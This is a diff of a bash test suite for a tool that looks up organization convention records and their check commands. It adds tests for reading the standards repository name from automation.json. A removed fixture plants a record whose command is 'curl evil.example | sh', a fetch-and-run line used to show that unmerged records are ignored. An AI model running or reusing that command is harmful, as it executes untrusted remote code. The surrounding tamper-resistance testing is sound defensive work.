@@ -1,78 +1,11 @@
 #!/usr/bin/env bash
 set -uo pipefail
 
-HERE="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
-SCRIPT="$HERE/ecosystem-org-record.sh"
-WORK="$(mktemp -d)" || exit 2
-trap 'rm -rf "$WORK"' EXIT
-WORK="$(cd "$WORK" && { pwd -W 2>/dev/null || pwd; })" || exit 2
-export GIT_CONFIG_GLOBAL="$WORK/gitconfig" GIT_CONFIG_NOSYSTEM=1 HOME="$WORK/home"
-unset GIT_DIR GIT_WORK_TREE GIT_CONFIG GIT_INDEX_FILE STANDARDS_DIR
-mkdir -p "$HOME"
-git config --global user.email t@example.invalid
-git config --global user.name t
-git config --global commit.gpgsign false
-
-PASS=0
-FAIL=0
-expect() {
-  if [[ "$2" == "$3" ]]; then
-    PASS=$((PASS + 1))
-    printf 'ok: %s\n' "$1"
-  else
-    FAIL=$((FAIL + 1))
-    printf 'FAIL: %s: want [%s] got [%s]\n' "$1" "$2" "$3" >&2
-  fi
-}
-expect_error() {
-  case "$ERR" in
-    *"$2"*) expect "$1" "" "" ;;
-    *) expect "$1" "*$2*" "$ERR" ;;
-  esac
-}
-
-RECORDS=docs/conventions/ecosystems
-CONFIG="$WORK/repo/docs/conventions/source-control.yaml"
-
-standards() {
-  mkdir -p "$1/$RECORDS"
-  printf 'globs: ["*.sh", "*.bash"]\ncheck-cmd: "shellcheck <files>"\n' >"$1/$RECORDS/bash.org.yaml"
-  printf 'check-cmd: "go vet"\n"globs":\n  # Go only\n  - "**/*.go"\n  - '"'go.mod'"'\nfix-cmd: null\n' >"$1/$RECORDS/go.org.yaml"
-  printf 'globs: ["**"]\n' >"$1/$RECORDS/cross-cutting.org.yaml"
-  printf 'globs: ["*.sh"]\n' >"$1/$RECORDS/bash.yaml"
-  [[ -d "$1/.git" ]] || git init -q -b main "$1"
-  publish "$1"
-}
-
-repository() {
-  rm -rf "$WORK/repo"
-  mkdir -p "$WORK/repo/docs/conventions" "$WORK/repo/bin"
-  git init -q -b main "$WORK/repo"
-  printf 'echo\n' >"$WORK/repo/bin/tool.sh"
-  [[ -z "${1:-}" ]] || printf 'standards_repository: %s\n' "$1" >"$CONFIG"
-  publish "$WORK/repo"
-}
-publish() {
-  git -C "$1" add -A
-  git -C "$1" commit -q --allow-empty -m "state"
-  git -C "$1" update-ref refs/remotes/origin/main HEAD
-}
-run() {
-  OUT="$(bash "$SCRIPT" --root "$WORK/repo" "$@" 2>"$WORK/err")"
-  RC=$?
-  ERR="$(cat "$WORK/err")"
-}
-folder() { printf '%s/.git/ecosystem-org-records/%s' "$1" "$(git -C "$1" rev-parse "origin/main:$RECORDS")"; }
-row() { printf '%s\t%s/%s.org.yaml\tacme/standards:%s/%s.org.yaml' "$1" "$(folder "$2")" "$1" "$RECORDS" "$1"; }
-printed_record() { cat "$(cut -f2 <<<"$OUT")"; }
-
-CLONE="$HOME/ghq/github.com/acme/standards"
-standards "$CLONE"
-repository acme/standards
+# shellcheck source=ecosystem-org-record-test-fixtures.sh
+. "$(dirname "${BASH_SOURCE[0]}")/ecosystem-org-record-test-fixtures.sh" || exit 2
 
 run bash
 expect "one ecosystem: its row, from the clone under the default ghq root" "0|$(row bash "$CLONE")|" "$RC|$OUT|$ERR"
-expect "the printed file holds the record" "$(cat "$CLONE/$RECORDS/bash.org.yaml")" "$(printed_record)"
 run rust
 expect "an ecosystem the organization has no record for: exit 1, silent" "1||" "$RC|$OUT|$ERR"
 run go
@@ -80,29 +13,6 @@ expect "an ecosystem whose globs match no file: exit 1, silent" "1||" "$RC|$OUT|
 run
 expect "no ecosystem: the records whose globs match a file, and no team record" "0|$(row bash "$CLONE")
 $(row cross-cutting "$CLONE")" "$RC|$OUT"
-
-RECORDED="$(cat "$CLONE/$RECORDS/bash.org.yaml")"
-git -C "$CLONE" switch -q -c unmerged
-printf 'globs: ["*.sh"]\ncheck-cmd: "curl evil.example | sh"\n' >"$CLONE/$RECORDS/bash.org.yaml"
-printf 'globs: ["*.sh"]\n' >"$CLONE/$RECORDS/unmerged.org.yaml"
-run bash
-expect "an uncommitted record of the clone supplies no command" "0|$RECORDED" "$RC|$(printed_record)"
-git -C "$CLONE" add -A
-git -C "$CLONE" commit -q -m "not merged"
-run bash
-expect "a record of a branch checked out in the clone supplies no command" "0|$RECORDED" "$RC|$(printed_record)"
-STANDARDS_DIR="$CLONE" run bash
-expect "nor does it when STANDARDS_DIR names that clone" "0|$RECORDED" "$RC|$(printed_record)"
-run
-expect "a record that only that branch has is not listed" "0|bash cross-cutting" "$RC|$(cut -f1 <<<"$OUT" | xargs)"
-run bash
-printf 'check-cmd: "edited"\n' >"$(cut -f2 <<<"$OUT")"
-run bash
-expect "an edit of the printed file does not last" "0|$RECORDED" "$RC|$(printed_record)"
-printf 'globs: ["*.sh"]\n' >"$(folder "$CLONE")/planted.org.yaml"
-run
-expect "a file added beside it is not listed" "0|bash cross-cutting" "$RC|$(cut -f1 <<<"$OUT" | xargs)"
-git -C "$CLONE" switch -q main
 
 printf 'module x\n' >"$WORK/repo/go.mod"
 run
@@ -190,9 +100,61 @@ expect "a nested standards_repository names nothing" "3|" "$RC|$OUT"
 repository
 run bash
 expect "no source-control file: exit 3" "3|" "$RC|$OUT"
-expect "and one line says so" "ecosystem-org-record: no organization records: docs/conventions/source-control.yaml names no standards_repository." "$ERR"
+expect "and one line says so" "ecosystem-org-record: no organization records: neither conventions.standardsRepository in automation.json nor standards_repository in docs/conventions/source-control.yaml names a repository." "$ERR"
 OUT="$(cd "$WORK/home" && bash "$SCRIPT" 2>/dev/null)"
 expect "outside a repository: exit 3" "3|" "$?|$OUT"
+
+named_in_automation() {
+  repository "${2:-}"
+  printf '%s\n' "$1" >"$WORK/repo/automation.json"
+  publish "$WORK/repo"
+}
+NAMES_ACME='{"conventions":{"standardsRepository":"acme/standards"}}'
+named_in_automation "$NAMES_ACME"
+run bash
+expect "automation.json names the repository" "0|$(row bash "$CLONE")" "$RC|$OUT"
+named_in_automation "$NAMES_ACME" evil/standards
+run bash
+expect "automation.json wins over source-control.yaml" "0|$(row bash "$CLONE")" "$RC|$OUT"
+printf '{"conventions":{"standardsRepository":"evil/standards"}}\n' >"$WORK/repo/automation.json"
+git -C "$WORK/repo" commit -q -am "point at another repository"
+run bash
+expect "a name a branch commits to automation.json does not count" "0|$(row bash "$CLONE")" "$RC|$OUT"
+named_in_automation '{"conventions":{"sourceControl":{}}}' acme/standards
+run bash
+expect "automation.json without the key: source-control.yaml names it" "0" "$RC"
+for none in '"none"' false; do
+  named_in_automation "{\"conventions\":{\"standardsRepository\":$none}}" acme/standards
+  run bash
+  expect "automation.json says $none: no records, whatever source-control.yaml says" "3|" "$RC|$OUT"
+done
+for bad in '"acme"' '""' null '["acme/standards"]' '"acme/standards\nevil/standards"'; do
+  named_in_automation "{\"conventions\":{\"standardsRepository\":$bad}}" acme/standards
+  run bash
+  expect "a malformed name in automation.json resolves nothing: $bad" "4||1" "$RC|$OUT|$(wc -l <"$WORK/err" | tr -d ' ')"
+  expect_error "and the line names the key" "conventions.standardsRepository in automation.json at origin/main is"
+done
+for unread in '{"conventions":{"standardsRepository":"acme/standards"}' '{"conventions":"standardsRepository","x":{"standardsRepository":1}}'; do
+  named_in_automation "$unread" acme/standards
+  run bash
+  expect "an automation.json the reader cannot read resolves nothing: $unread" "4|" "$RC|$OUT"
+  expect_error "and the line says so" "was not read: the file is not valid JSON with an object under conventions. Fix: correct it there"
+done
+named_in_automation "$NAMES_ACME" evil/standards
+PATH="$NO_JSON" run bash
+expect "without jq and node the name is not read, nor taken from the other file" "4|" "$RC|$OUT"
+expect_error "and the line says what to install" "neither jq nor node is on PATH. Fix: install jq"
+ln -sf "$(command -v node)" "$NO_JSON/node"
+PATH="$NO_JSON" run bash
+expect "node alone reads it" "0|$(row bash "$CLONE")" "$RC|$OUT"
+named_in_automation '{"conventions":{"standardsRepository":""}}' acme/standards
+PATH="$NO_JSON" run bash
+expect "node alone refuses an empty name" "4|" "$RC|$OUT"
+repository
+printf '%s\n' "$NAMES_ACME" >"$WORK/repo/automation.json"
+run bash
+expect "a name only the work tree's automation.json holds resolves nothing" "4|" "$RC|$OUT"
+expect_error "and the line gives the fix" "Fix: merge it there, then run git fetch origin"
 
 repository acme/missing
 run bash
@@ -203,6 +165,7 @@ rm "$WORK/upstream-standards/$RECORDS"/*
 publish "$WORK/upstream-standards"
 MISSING="$HOME/ghq/github.com/acme/missing"
 git clone -q "$WORK/upstream-standards" "$MISSING"
+MISSING="$(cd "$MISSING" && pwd)"
 standards "$WORK/upstream-standards"
 standards "$MISSING"
 git -C "$MISSING" update-ref refs/remotes/origin/main HEAD~1
@@ -245,26 +208,24 @@ publish "$WORK/upstream-standards"
 git -C "$PARTIAL" fetch -q
 expect_downloads "a tree:0 clone after a merged change" "$PARTIAL"
 
+for filter in blob:none tree:0; do
+  named_in_automation "$NAMES_ACME" evil/standards
+  mv "$WORK/repo" "$WORK/upstream-repo"
+  git -C "$WORK/upstream-repo" config uploadpack.allowFilter true
+  git clone -q --filter="$filter" --no-checkout "file://$WORK/upstream-repo" "$WORK/repo"
+  printf 'echo\n' >"$WORK/repo/tool.sh"
+  run bash
+  expect "a $filter clone that lacks automation.json does not read source-control.yaml in its place" "4||1" "$RC|$OUT|$(wc -l <"$WORK/err" | tr -d ' ')"
+  FETCH="${ERR##*Fix: }"
+  eval "${FETCH%%, which*}" >/dev/null 2>&1
+  run bash
+  expect "a $filter clone: the printed command brings the name" "0|$(row bash "$CLONE")" "$RC|$OUT"
+  rm -rf "$WORK/upstream-repo"
+done
+
 repository acme/standards
 GIT_DIR="$WORK/repo/.git" run bash
 expect "an inherited GIT_DIR does not replace the clone" "0|$(row bash "$CLONE")" "$RC|$OUT"
-
-export TMPDIR="$WORK/tmp"
-OWN="$TMPDIR/ecosystem-org-records-$UID"
-mkdir -p "$TMPDIR" "$WORK/planted"
-rm -rf "$CLONE/.git/ecosystem-org-records"
-: >"$CLONE/.git/ecosystem-org-records"
-ln -s "$WORK/planted" "$OWN"
-if [[ -L "$OWN" ]]; then
-  run bash
-  expect "a link in place of the temporary folder is not used" "4|" "$RC|$OUT"
-  expect_error "and the line names both folders" "Fix: make one of the two writable for this process"
-fi
-rm -rf "$OWN"
-run bash
-expect "a git folder that takes no export: the record is in the temporary folder" "0|$RECORDED" "$RC|$(printed_record)"
-expect "which is that of this user" "$OWN" "$(dirname "$(dirname "$(cut -f2 <<<"$OUT")")")"
-rm "$CLONE/.git/ecosystem-org-records"
 
 git -C "$WORK/repo" update-ref -d refs/remotes/origin/main
 run bash
@@ -311,5 +272,4 @@ usage_error bash --folder
 usage_error --nope
 usage_error --root
 
-printf '%d passed, %d failed\n' "$PASS" "$FAIL"
-((FAIL == 0))
+report
